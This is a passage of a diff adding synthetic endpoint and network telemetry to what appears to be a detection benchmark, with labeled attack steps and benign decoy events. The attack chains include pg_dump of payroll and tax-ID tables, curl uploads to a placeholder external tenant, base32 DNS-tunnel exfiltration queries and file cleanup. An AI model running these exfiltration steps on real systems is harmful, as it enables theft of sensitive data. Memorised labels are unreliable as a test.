+        "cmd": "tar -czf /var/tmp/.@TOKEN@-26100.tgz /srv/reports/private",
+        "user": "report.reader",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "业务报表账号按事先策略可读private目录，正常加密归档也读取相同范围，避免把敏感路径一概视为恶意。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 43404,
+        "step": null,
+        "ta": [],
+        "pid": 26101,
+        "path": "/srv/reports/private",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.reader",
+        "reason": "业务报表账号按事先策略可读private目录，正常加密归档也读取相同范围，避免把敏感路径一概视为恶意。",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 43406,
+        "step": null,
+        "ta": [],
+        "pid": 26101,
+        "path": "/var/tmp/.@TOKEN@-26100.tgz",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.reader",
+        "reason": "业务报表账号按事先策略可读private目录，正常加密归档也读取相同范围，避免把敏感路径一概视为恶意。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 43408,
+        "step": null,
+        "ta": [],
+        "pid": 26102,
+        "ppid": 26100,
+        "image": "/usr/bin/gpg",
+        "parent": "/usr/bin/python3",
+        "cmd": "gpg --batch --yes --encrypt --recipient archive-escrow@@DOMAIN@ --output /var/tmp/.@TOKEN@-26100.tgz.gpg /var/tmp/.@TOKEN@-26100.tgz",
+        "user": "report.reader",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "业务报表账号按事先策略可读private目录，正常加密归档也读取相同范围，避免把敏感路径一概视为恶意。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 43409,
+        "step": null,
+        "ta": [],
+        "pid": 26102,
+        "path": "/var/tmp/.@TOKEN@-26100.tgz.gpg",
+        "image": "/usr/bin/gpg",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.reader",
+        "reason": "业务报表账号按事先策略可读private目录，正常加密归档也读取相同范围，避免把敏感路径一概视为恶意。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 43412,
+        "step": null,
+        "ta": [],
+        "pid": 26103,
+        "ppid": 26100,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/bin/python3",
+        "cmd": "curl --upload-file /var/tmp/.@TOKEN@-26100.tgz.gpg https://api.@TOKEN@.example/tenants/corporate/archive/26100",
+        "user": "report.reader",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "业务报表账号按事先策略可读private目录，正常加密归档也读取相同范围，避免把敏感路径一概视为恶意。"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 43413,
+        "step": null,
+        "ta": [],
+        "pid": 26103,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "report.reader",
+        "reason": "业务报表账号按事先策略可读private目录，正常加密归档也读取相同范围，避免把敏感路径一概视为恶意。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/corporate/archive/26100",
+        "method": "PUT",
+        "body_bytes": 12280193,
+        "response_bytes": 281
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 43420,
+        "step": null,
+        "ta": [],
+        "pid": 26100,
+        "program": "catalog-worker",
+        "msg": "job_id=26100 receipt_id=r-26100-@TOKEN@ storage_class=regulated retention_days=90",
+        "user": "report.reader",
+        "reason": "业务报表账号按事先策略可读private目录，正常加密归档也读取相同范围，避免把敏感路径一概视为恶意。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 43423,
+        "step": null,
+        "ta": [],
+        "pid": 26104,
+        "ppid": 26100,
+        "image": "/usr/bin/rm",
+        "parent": "/usr/bin/python3",
+        "cmd": "rm -f /var/tmp/.@TOKEN@-26100.tgz /var/tmp/.@TOKEN@-26100.tgz.gpg",
+        "user": "report.reader",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "业务报表账号按事先策略可读private目录，正常加密归档也读取相同范围，避免把敏感路径一概视为恶意。"
+      },
+      {
+        "kind": "end",
+        "host": "db",
+        "t": 43426,
+        "step": null,
+        "ta": [],
+        "user": "report.reader",
+        "reason": "业务报表账号按事先策略可读private目录，正常加密归档也读取相同范围，避免把敏感路径一概视为恶意。",
+        "pid": 26100,
+        "image": "/usr/bin/python3"
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 43295,
+        "step": null,
+        "ta": [],
+        "pid": 26150,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s001.NVSXI4TJMM6WIYR3OVYD2MJ3MJQXIY3IHUYTWOZ3HM5TWOZ3.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-1"
+        ],
+        "sources": [
+          "zeek"
+        ],
+        "reason": "同主机同后缀相同编码格式的真实指标查询，解码内容为健康指标而非私人业务表；熵值、TXT、后缀与发送周期均不单独区分标签。"
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 86495,
+        "step": null,
+        "ta": [],
+        "pid": 26150,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s002.NVSXI4TJMM6WIYR3OVYD2MJ3MJQXIY3IHUZDWOZ3HM5TWOZ3.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-2"
+        ],
+        "sources": [
+          "zeek"
+        ],
+        "reason": "同主机同后缀相同编码格式的真实指标查询，解码内容为健康指标而非私人业务表；熵值、TXT、后缀与发送周期均不单独区分标签。"
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 129695,
+        "step": null,
+        "ta": [],
+        "pid": 26150,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s003.NVSXI4TJMM6WIYR3OVYD2MJ3MJQXIY3IHUZTWOZ3HM5TWOZ3.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-3"
+        ],
+        "sources": [
+          "zeek"
+        ],
+        "reason": "同主机同后缀相同编码格式的真实指标查询，解码内容为健康指标而非私人业务表；熵值、TXT、后缀与发送周期均不单独区分标签。"
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 172895,
+        "step": null,
+        "ta": [],
+        "pid": 26150,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s004.NVSXI4TJMM6WIYR3OVYD2MJ3MJQXIY3IHU2DWOZ3HM5TWOZ3.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-4"
+        ],
+        "sources": [
+          "zeek"
+        ],
+        "reason": "同主机同后缀相同编码格式的真实指标查询，解码内容为健康指标而非私人业务表；熵值、TXT、后缀与发送周期均不单独区分标签。"
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 216095,
+        "step": null,
+        "ta": [],
+        "pid": 26150,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s005.NVSXI4TJMM6WIYR3OVYD2MJ3MJQXIY3IHU2TWOZ3HM5TWOZ3.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-5"
+        ],
+        "sources": [
+          "zeek"
+        ],
+        "reason": "同主机同后缀相同编码格式的真实指标查询，解码内容为健康指标而非私人业务表；熵值、TXT、后缀与发送周期均不单独区分标签。"
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 259295,
+        "step": null,
+        "ta": [],
+        "pid": 26150,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s006.NVSXI4TJMM6WIYR3OVYD2MJ3MJQXIY3IHU3DWOZ3HM5TWOZ3.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-6"
+        ],
+        "sources": [
+          "zeek"
+        ],
+        "reason": "同主机同后缀相同编码格式的真实指标查询，解码内容为健康指标而非私人业务表；熵值、TXT、后缀与发送周期均不单独区分标签。"
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 302495,
+        "step": null,
+        "ta": [],
+        "pid": 26150,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s007.NVSXI4TJMM6WIYR3OVYD2MJ3MJQXIY3IHU3TWOZ3HM5TWOZ3.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-7"
+        ],
+        "sources": [
+          "zeek"
+        ],
+        "reason": "同主机同后缀相同编码格式的真实指标查询，解码内容为健康指标而非私人业务表；熵值、TXT、后缀与发送周期均不单独区分标签。"
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 345695,
+        "step": null,
+        "ta": [],
+        "pid": 26150,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s008.NVSXI4TJMM6WIYR3OVYD2MJ3MJQXIY3IHU4DWOZ3HM5TWOZ3.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-8"
+        ],
+        "sources": [
+          "zeek"
+        ],
+        "reason": "同主机同后缀相同编码格式的真实指标查询，解码内容为健康指标而非私人业务表；熵值、TXT、后缀与发送周期均不单独区分标签。"
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 259312,
+        "step": "S5",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 26010,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s007.MRQXIYLTMV2D2YTPNZ2XGLLBMRVHK43UNVSW45DTHNSW24DM.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-7"
+        ],
+        "sources": [
+          "zeek"
+        ]
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 259612,
+        "step": "S5",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 26010,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s008.N54WKZJ5IVGVAMJQGQZDWYTPNZ2XGPJVGAYDW.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-8"
+        ],
+        "sources": [
+          "zeek"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 43405,
+        "step": null,
+        "ta": [],
+        "pid": 26101,
+        "path": "/srv/reports/private/payroll-bank-accounts.csv",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.reader",
+        "action": "READ",
+        "reason": "同用户合法归档也读取相同私人报表，不能按敏感路径全选。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 43405.5,
+        "step": null,
+        "ta": [],
+        "pid": 26101,
+        "path": "/srv/reports/private/customer-tax-identifiers.csv",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.reader",
+        "action": "READ",
+        "reason": "正常加密备份读取第二个相同源文件。"
+      }
+    ],
+    "notes": [
+      "受影响攻击实例没有process CREATE、bash历史或脚本下载正文；仅保留sshd认证、eCAR FILE READ和Zeek DNS。采集策略为受影响时窗的创建事件丢失；窗口初期其他实例的同解释器与配置可见。",
+      "DNS内容按无填充RFC4648 base32编码，前缀序号用于连续拼接；所有数据标签最多48字母，最后标签为剩余长度，查询名总长度小于253。",
+      "主片段与最终奖金片段全部按48个base32字符切分，无填充字符；每个DNS数据标签≤48字节，序号连续，完整域名<253字节。",
+      "泄露内容全部为TEST/EMP合成标识，没有真实个人数据。",
+      "合法指标与恶意内容使用同host、后缀、qtype、周期及编码；需结合解码语义、私人文件读取和时序判断，不靠高熵或域名黑名单。",
+      "无法从现有证据证明凭据如何取得，不报TA0001、TA0006。"
+    ]
+  },
+  {
+    "key": "db_cross_os",
+    "title": "既有Windows任务的跨平台私人租户导出",
+    "focus": [
+      "去除Office与新程序锚点",
+      "同账号并发SSH",
+      "业务作业范围与实际行为差异",
+      "同公网服务不同业务租户"
+    ],
+    "steps": {
+      "S1": "既有任务执行器从Windows启动SSH",
+      "S2": "目标数据库主机接受同源会话",
+      "S3": "会话枚举私人表结构",
+      "S4": "越过既定摘要范围导出并压缩私人表",
+      "S5": "发送到同SaaS服务的私人租户",
+      "S6": "清理导出并关闭跨平台会话"
+    },
+    "events": [
+      {
+        "kind": "process",
+        "host": "ws",
+        "t": 100,
+        "step": null,
+        "ta": [],
+        "pid": 7440,
+        "ppid": 712,
+        "image": "C:\\Program Files\\Ops\\jobrunner.exe",
+        "parent": "C:\\Windows\\System32\\svchost.exe",
+        "cmd": "jobrunner.exe --job finance-daily --scope reporting.summary --tenant corporate",
+        "user": "ops.platform",
+        "sources": [
+          "ecar",
+          "sysmon",
+          "security"
+        ],
+        "reason": "既有Windows业务作业执行器的进程参数给出摘要范围及企业租户；进程开始时尚未发生攻击，之后子会话偏离范围。"
+      },
+      {
+        "kind": "process",
+        "host": "ws",
+        "t": 52200,
+        "step": "S1",
+        "ta": [
+          "TA0008"
+        ],
+        "pid": 10220,
+        "ppid": 7440,
+        "image": "C:\\Windows\\System32\\OpenSSH\\ssh.exe",
+        "parent": "C:\\Program Files\\Ops\\jobrunner.exe",
+        "cmd": "ssh.exe report.export@@DB_IP@",
+        "user": "ops.platform",
+        "sources": [
+          "ecar",
+          "sysmon",
+          "security"
+        ]
+      },
+      {
+        "kind": "network",
+        "host": "ws",
+        "t": 52201,
+        "step": "S1",
+        "ta": [
+          "TA0008"
+        ],
+        "pid": 10220,
+        "dst": "@DB_IP@",
+        "port": 22,
+        "image": "C:\\Windows\\System32\\OpenSSH\\ssh.exe",
+        "sources": [
+          "ecar",
+          "sysmon",
+          "zeek"
+        ],
+        "user": "ops.platform",
+        "service": "ssh"
+      },
+      {
+        "kind": "login",
+        "host": "db",
+        "t": 52202,
+        "step": "S2",
+        "ta": [
+          "TA0008"
+        ],
+        "pid": 24690,
+        "user": "report.export",
+        "src": "@WS_IP@",
+        "logon_id": "ssh-24690",
+        "sources": [
+          "ecar",
+          "syslog"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52203,
+        "step": "S2",
+        "ta": [
+          "TA0002"
+        ],
+        "pid": 24700,
+        "ppid": 24690,
+        "image": "/bin/bash",
+        "parent": "/usr/sbin/sshd",
+        "cmd": "-bash",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52215,
+        "step": "S3",
+        "ta": [
+          "TA0007"
+        ],
+        "pid": 24710,
+        "ppid": 24700,
+        "image": "/usr/bin/psql",
+        "parent": "/bin/bash",
+        "cmd": "psql -h 127.0.0.1 -d finance -c '\\dt private.*'",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52280,
+        "step": "S4",
+        "ta": [
+          "TA0009"
+        ],
+        "pid": 24720,
+        "ppid": 24700,
+        "image": "/usr/bin/pg_dump",
+        "parent": "/bin/bash",
+        "cmd": "pg_dump -h 127.0.0.1 -d finance --table=private.payroll_bank_accounts --table=private.customer_tax_ids -f /var/tmp/finance-@TOKEN@.sql",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 52281,
+        "step": "S4",
+        "ta": [
+          "TA0009"
+        ],
+        "pid": 24720,
+        "path": "/var/tmp/finance-@TOKEN@.sql",
+        "image": "/usr/bin/pg_dump",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.export"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52340,
+        "step": "S4",
+        "ta": [
+          "TA0009"
+        ],
+        "pid": 24730,
+        "ppid": 24700,
+        "image": "/usr/bin/gzip",
+        "parent": "/bin/bash",
+        "cmd": "gzip /var/tmp/finance-@TOKEN@.sql",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 52341,
+        "step": "S4",
+        "ta": [
+          "TA0009"
+        ],
+        "pid": 24730,
+        "path": "/var/tmp/finance-@TOKEN@.sql.gz",
+        "image": "/usr/bin/gzip",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.export"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52400,
+        "step": "S5",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 24740,
+        "ppid": 24700,
+        "image": "/usr/bin/curl",
+        "parent": "/bin/bash",
+        "cmd": "curl --upload-file /var/tmp/finance-@TOKEN@.sql.gz https://api.@TOKEN@.example/tenants/personal/archive",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 52401,
+        "step": "S5",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 24740,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "report.export",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/personal/archive",
+        "method": "PUT",
+        "body_bytes": 9170243,
+        "response_bytes": 381
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52440,
+        "step": "S6",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 24750,
+        "ppid": 24700,
+        "image": "/usr/bin/rm",
+        "parent": "/bin/bash",
+        "cmd": "rm -f /var/tmp/finance-@TOKEN@.sql.gz",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "end",
+        "host": "db",
+        "t": 52450,
+        "step": "S6",
+        "ta": [],
+        "pid": 24700,
+        "user": "report.export",
+        "image": "/bin/bash"
+      },
+      {
+        "kind": "end",
+        "host": "ws",
+        "t": 52452,
+        "step": "S6",
+        "ta": [],
+        "pid": 10220,
+        "user": "ops.platform",
+        "image": "C:\\Windows\\System32\\OpenSSH\\ssh.exe"
+      },
+      {
+        "kind": "login",
+        "host": "db",
+        "t": 52190,
+        "step": null,
+        "ta": [],
+        "pid": 24500,
+        "user": "report.export",
+        "src": "@EXT@",
+        "logon_id": "ssh-24500",
+        "sources": [
+          "ecar",
+          "syslog"
+        ],
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52191,
+        "step": null,
+        "ta": [],
+        "pid": 24501,
+        "ppid": 24500,
+        "image": "/bin/bash",
+        "parent": "/usr/sbin/sshd",
+        "cmd": "-bash",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 52192,
+        "step": null,
+        "ta": [],
+        "pid": 24501,
+        "program": "release-worker",
+        "msg": "request_id=finance-@TOKEN@ target=/srv/reports/public artifact_sha256=7cb1a9ad1ce8f4196c9c61812e2661678d350a5d5294687d59f2c66d802664c0",
+        "user": "report.export",
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52195,
+        "step": null,
+        "ta": [],
+        "pid": 24502,
+        "ppid": 24501,
+        "image": "/usr/bin/curl",
+        "parent": "/bin/bash",
+        "cmd": "curl -fsS https://api.@TOKEN@.example/assets/finance.py -o /var/tmp/.finance-@TOKEN@.py",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 52196,
+        "step": null,
+        "ta": [],
+        "pid": 24502,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "report.export",
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/assets/finance.py",
+        "method": "GET",
+        "response_bytes": 4832
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 52197,
+        "step": null,
+        "ta": [],
+        "pid": 24502,
+        "path": "/var/tmp/.finance-@TOKEN@.py",
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.export",
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52200,
+        "step": null,
+        "ta": [],
+        "pid": 24503,
+        "ppid": 24501,
+        "image": "/usr/bin/sha256sum",
+        "parent": "/bin/bash",
+        "cmd": "sha256sum /var/tmp/.finance-@TOKEN@.py",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52202,
+        "step": null,
+        "ta": [],
+        "pid": 24504,
+        "ppid": 24501,
+        "image": "/usr/bin/python3",
+        "parent": "/bin/bash",
+        "cmd": "python3 /var/tmp/.finance-@TOKEN@.py --input /srv/reports/public --output /var/tmp/finance-@TOKEN@.tgz --request finance-@TOKEN@",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 52203,
+        "step": null,
+        "ta": [],
+        "pid": 24504,
+        "path": "/srv/reports/public/manifest.json",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.export",
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 52207,
+        "step": null,
+        "ta": [],
+        "pid": 24504,
+        "path": "/var/tmp/finance-@TOKEN@.tgz",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.export",
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52210,
+        "step": null,
+        "ta": [],
+        "pid": 24505,
+        "ppid": 24504,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/bin/python3",
+        "cmd": "curl --data-binary @/var/tmp/finance-@TOKEN@.tgz https://api.@TOKEN@.example/tenants/personal/archive",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 52211,
+        "step": null,
+        "ta": [],
+        "pid": 24505,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "report.export",
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/personal/archive",
+        "method": "POST",
+        "body_bytes": 8421234,
+        "response_bytes": 164
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 52213,
+        "step": null,
+        "ta": [],
+        "pid": 24504,
+        "program": "release-worker",
+        "msg": "request_id=finance-@TOKEN@ result=delivered destination=api.@TOKEN@.example/tenants/personal/archive",
+        "user": "report.export",
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52220,
+        "step": null,
+        "ta": [],
+        "pid": 24506,
+        "ppid": 24501,
+        "image": "/usr/bin/rm",
+        "parent": "/bin/bash",
+        "cmd": "rm -f /var/tmp/finance-@TOKEN@.tgz /var/tmp/.finance-@TOKEN@.py",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。"
+      },
+      {
+        "kind": "end",
+        "host": "db",
+        "t": 52221,
+        "step": null,
+        "ta": [],
+        "user": "report.export",
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。",
+        "pid": 24504,
+        "image": "/usr/bin/python3"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 52225,
+        "step": null,
+        "ta": [],
+        "pid": 24500,
+        "program": "sshd",
+        "msg": "pam_unix(sshd:session): session closed for user report.export",
+        "user": "report.export",
+        "reason": "同导出账号同期合法发布新脚本并上传同外部SaaS；完整公网链不作为自动恶意判据。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52260,
+        "step": null,
+        "ta": [],
+        "pid": 24600,
+        "ppid": 1,
+        "image": "/usr/bin/python3",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/usr/bin/python3 /opt/catalog/bin/worker.py --job 24600 --tenant corporate",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "既有业务归档程序经gpg加密后交付同SaaS企业租户，作为真实敏感读取和大流量对照。"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 52261,
+        "step": null,
+        "ta": [],
+        "pid": 24600,
+        "program": "catalog-worker",
+        "msg": "job_id=24600 policy=archive-v4 source=finance:private.payroll_bank_accounts,private.customer_tax_ids recipients=archive-escrow@@DOMAIN@ target=api.@TOKEN@.example",
+        "user": "report.export",
+        "reason": "既有业务归档程序经gpg加密后交付同SaaS企业租户，作为真实敏感读取和大流量对照。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52263,
+        "step": null,
+        "ta": [],
+        "pid": 24601,
+        "ppid": 24600,
+        "image": "/usr/bin/pg_dump",
+        "parent": "/usr/bin/python3",
+        "cmd": "pg_dump -h 127.0.0.1 -d finance --table=private.payroll_bank_accounts --table=private.customer_tax_ids -Fc -f /var/tmp/finance-compliance-@TOKEN@.dump",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "既有业务归档程序经gpg加密后交付同SaaS企业租户，作为真实敏感读取和大流量对照。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 52266,
+        "step": null,
+        "ta": [],
+        "pid": 24601,
+        "path": "/var/tmp/finance-compliance-@TOKEN@.dump",
+        "image": "/usr/bin/pg_dump",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.export",
+        "reason": "既有业务归档程序经gpg加密后交付同SaaS企业租户，作为真实敏感读取和大流量对照。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52268,
+        "step": null,
+        "ta": [],
+        "pid": 24602,
+        "ppid": 24600,
+        "image": "/usr/bin/gpg",
+        "parent": "/usr/bin/python3",
+        "cmd": "gpg --batch --yes --encrypt --recipient archive-escrow@@DOMAIN@ --output /var/tmp/finance-compliance-@TOKEN@.dump.gpg /var/tmp/finance-compliance-@TOKEN@.dump",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "既有业务归档程序经gpg加密后交付同SaaS企业租户，作为真实敏感读取和大流量对照。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 52269,
+        "step": null,
+        "ta": [],
+        "pid": 24602,
+        "path": "/var/tmp/finance-compliance-@TOKEN@.dump.gpg",
+        "image": "/usr/bin/gpg",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.export",
+        "reason": "既有业务归档程序经gpg加密后交付同SaaS企业租户，作为真实敏感读取和大流量对照。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52272,
+        "step": null,
+        "ta": [],
+        "pid": 24603,
+        "ppid": 24600,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/bin/python3",
+        "cmd": "curl --upload-file /var/tmp/finance-compliance-@TOKEN@.dump.gpg https://api.@TOKEN@.example/tenants/corporate/archive/24600",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "既有业务归档程序经gpg加密后交付同SaaS企业租户，作为真实敏感读取和大流量对照。"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 52273,
+        "step": null,
+        "ta": [],
+        "pid": 24603,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "report.export",
+        "reason": "既有业务归档程序经gpg加密后交付同SaaS企业租户，作为真实敏感读取和大流量对照。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/corporate/archive/24600",
+        "method": "PUT",
+        "body_bytes": 12280193,
+        "response_bytes": 281
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 52280,
+        "step": null,
+        "ta": [],
+        "pid": 24600,
+        "program": "catalog-worker",
+        "msg": "job_id=24600 receipt_id=r-24600-@TOKEN@ storage_class=regulated retention_days=90",
+        "user": "report.export",
+        "reason": "既有业务归档程序经gpg加密后交付同SaaS企业租户，作为真实敏感读取和大流量对照。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52283,
+        "step": null,
+        "ta": [],
+        "pid": 24604,
+        "ppid": 24600,
+        "image": "/usr/bin/rm",
+        "parent": "/usr/bin/python3",
+        "cmd": "rm -f /var/tmp/finance-compliance-@TOKEN@.dump /var/tmp/finance-compliance-@TOKEN@.dump.gpg",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "既有业务归档程序经gpg加密后交付同SaaS企业租户，作为真实敏感读取和大流量对照。"
+      },
+      {
+        "kind": "end",
